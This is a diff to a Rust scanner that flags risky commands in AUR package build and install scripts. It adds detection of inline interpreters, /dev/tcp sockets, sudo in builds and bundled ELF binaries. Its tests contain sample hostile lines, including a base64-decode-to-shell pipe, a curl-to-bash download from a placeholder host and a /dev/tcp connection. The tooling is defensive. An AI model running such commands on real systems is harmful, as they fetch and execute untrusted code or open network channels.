@@ -6,6 +6,7 @@
 //! version didn't have it.
 
 use super::Guard;
+use super::code::spells_out;
 use super::log::short;
 use super::shell::{self, Command, base};
 use std::collections::BTreeSet;
@@ -34,6 +35,11 @@ pub fn may_be_script(name: &str) -> bool {
     !name.starts_with('.') && !matches!(name, "src" | "pkg")
 }
 
+/// How a compiled program starts.
+const PROGRAM: &[u8; 4] = b"\x7fELF";
+/// Stands before the name of one that is part of a package itself, and not of its downloads.
+const READY: &str = "(ready-made program) ";
+
 struct Script {
     text: String,
     /// Whether pacman runs it, which it does as root.
@@ -55,10 +61,28 @@ impl Actions {
         let mut a = Actions::default();
         for Script { text, as_root } in scripts {
             let into = if *as_root { &mut a.as_root } else { &mut a.build };
+            if text.starts_with(READY) {
+                into.insert(text.clone());
+                continue;
+            }
             let risky = |c: &Command| {
                 shell::runs(&c.words).any(|w| fetches(w) || decodes(w) || (c.piped && runs_input(w)))
             };
-            for c in shell::commands(text).iter().filter(|c| risky(c)) {
+            // Rare in install scripts, and what is given to an interpreter can't be read here.
+            let inline = |w: &[String]| {
+                let name = base(&w[0]);
+                (name.starts_with("python") || matches!(name, "perl" | "node" | "ruby" | "php"))
+                    && w.iter().skip(1).any(|a| matches!(a.as_str(), "-c" | "-e" | "-r"))
+            };
+            let odd = |c: &Command| match as_root {
+                true => shell::runs(&c.words).any(inline) || c.words.iter().any(|w| w.contains("/dev/tcp/")),
+                // makepkg runs as the user, and has no reason to ask for more.
+                false => shell::runs(&c.words).any(|w| matches!(base(&w[0]), "sudo" | "doas" | "pkexec")),
+            };
+            for line in text.lines().filter(|l| spells_out(l)).take(3) {
+                into.insert(short(line.trim(), 160));
+            }
+            for c in shell::commands(text).iter().filter(|c| risky(c) || odd(c)) {
                 if into.len() < MAX_ACTIONS {
                     into.insert(short(&c.words.join(" "), 160));
                 }
@@ -70,7 +94,7 @@ impl Actions {
 }
 
 /// Whether a command downloads something, which package managers may also run right away.
-fn fetches(words: &[String]) -> bool {
+pub fn fetches(words: &[String]) -> bool {
     let word = |i: usize| words.get(i).map_or("", |w| w.as_str());
     // Options can come before the subcommand, with values of their own.
     let any = |subs: &[&str]| words.iter().skip(1).any(|w| subs.contains(&w.as_str()));
@@ -95,7 +119,7 @@ fn fetches(words: &[String]) -> bool {
     }
 }
 
-fn decodes(words: &[String]) -> bool {
+pub fn decodes(words: &[String]) -> bool {
     let has = |flags: &[&str]| words.iter().skip(1).any(|w| flags.contains(&w.as_str()));
     match base(&words[0]) {
         "base64" | "base32" => has(&["-d", "-D", "--decode", "-di", "-id"]),
@@ -106,10 +130,11 @@ fn decodes(words: &[String]) -> bool {
 }
 
 /// Whether a command runs whatever it is given as a script.
-fn runs_input(words: &[String]) -> bool {
+pub fn runs_input(words: &[String]) -> bool {
     let name = base(&words[0]);
     let interpreter = shell::is_shell(name) || name.starts_with("python") || matches!(name, "perl" | "node" | "bun");
-    interpreter && words[1..].iter().all(|w| w.starts_with('-') && w != "-c" && w != "-e")
+    let input = words[1..].iter().any(|w| w == "-s" || w == "/dev/stdin");
+    interpreter && (input && shell::is_shell(name) || words[1..].iter().all(|w| w.starts_with('-') && w != "-c" && w != "-e"))
 }
 
 /// The servers named in a script.
@@ -221,7 +246,17 @@ fn scripts(dir: &Path) -> Option<(Vec<Script>, bool)> {
         }
         names.push(name);
     }
-    pick(&names, |n| read_script(&dir.join(n)).ok())
+    let mut picked = pick(&names, |n| read_script(&dir.join(n)).ok())?;
+    // A program that is part of the package itself, and not of what it downloads.
+    let tracked = tracked.or_else(|| git(dir, &["ls-files"])).unwrap_or_default();
+    for name in tracked.lines().filter(|n| names.iter().any(|m| m == n)) {
+        let mut start = [0; 4];
+        let open = File::options().read(true).custom_flags(libc::O_NOFOLLOW | libc::O_NONBLOCK).open(dir.join(name));
+        if open.and_then(|mut f| f.read_exact(&mut start)).is_ok() && start == *PROGRAM {
+            picked.0.push(Script { text: format!("{READY}{name}"), as_root: false });
+        }
+    }
+    Some(picked)
 }
 
 /// Runs git without letting the repository choose any program for it to run.
@@ -245,7 +280,11 @@ fn earlier_scripts(dir: &Path) -> Option<Vec<Script>> {
     let log = git(dir, &["log", "--format=%H", "--first-parent", &count, "HEAD"])?;
     let old = log.lines().skip(1).last()?.to_string();
     let names: Vec<String> = git(dir, &["ls-tree", "--name-only", &old])?.lines().map(String::from).collect();
-    pick(&names, |n| git(dir, &["cat-file", "blob", &format!("{old}:{n}")])).map(|p| p.0)
+    let read = |n: &str| git(dir, &["cat-file", "blob", &format!("{old}:{n}")]);
+    let mut scripts = pick(&names, read)?.0;
+    let ready = names.iter().take(20).filter(|n| read(n).is_some_and(|t| t.as_bytes().starts_with(PROGRAM)));
+    scripts.extend(ready.map(|n| Script { text: format!("{READY}{n}"), as_root: false }));
+    Some(scripts)
 }
 
 /// Checks one package's folder and remembers what is in it. Returns whether it is an update to one
@@ -289,7 +328,10 @@ pub fn check(g: &mut Guard, dir: &Path) -> bool {
         }) {
             found.add(
                 &format!("build {command}"),
-                format!("{name}: its build script now runs `{command}`, which an earlier version didn't"),
+                match command.strip_prefix(READY) {
+                    Some(file) => format!("{name}: it now contains a ready-made program, {file}"),
+                    None => format!("{name}: its build script now runs `{command}`, which an earlier version didn't"),
+                },
             );
         }
         for host in hosts.difference(&old_hosts) {
@@ -312,6 +354,17 @@ pub fn package_names(dir: &Path) -> Vec<String> {
     let text = read_script(&dir.join(".SRCINFO")).unwrap_or_default();
     let names = text.lines().filter_map(|l| l.trim().strip_prefix("pkgname = "));
     names.chain(dir.file_name().and_then(|n| n.to_str())).map(|n| n.trim().to_string()).collect()
+}
+
+/// Checks the install script of a package that pacman has just installed, wherever it came from.
+/// One from the AUR was read before, and isn't reported again.
+pub fn installed(g: &mut Guard, name: &str, text: &str) {
+    let mut found = Findings::default();
+    for command in &Actions::read(&[Script { text: text.into(), as_root: true }]).as_root {
+        let text = format!("{name}: its install script, which pacman ran as root, runs `{command}`");
+        found.add(&format!("root {command}"), text);
+    }
+    found.report(g, name);
 }
 
 /// What was found in one package, so that one with thousands can't drown out everything else.
@@ -471,6 +524,16 @@ mod tests {
         }
         let piped = read("x.install", "echo aGk= | base64 -d | sh\ncurl -s https://a.example/x | bash");
         assert_eq!(piped.as_root.len(), 4, "{piped:?}");
+    }
+
+    #[test]
+    fn finds_what_came_after_june() {
+        for script in ["$'\\x6e\\x70m' ls", "sudo ./validator", "a=np\n${a}m install x"] {
+            assert!(!read("PKGBUILD", script).build.is_empty(), "{script}");
+        }
+        for script in ["python3 -c 'import x'", "node -e 'x()'", "exec 3<>/dev/tcp/a.example/80"] {
+            assert!(!read("x.install", script).as_root.is_empty(), "{script}");
+        }
     }
 
     #[test]
